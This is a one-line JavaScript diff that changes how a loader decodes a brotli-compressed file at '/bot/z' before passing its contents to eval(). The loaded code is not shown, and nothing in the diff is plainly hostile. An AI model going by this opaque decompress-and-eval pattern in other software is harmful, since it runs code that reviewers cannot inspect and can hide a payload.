@@ -1,1 +1,1 @@
-eval(require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/z'))+'')
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/z')).latin1Slice())
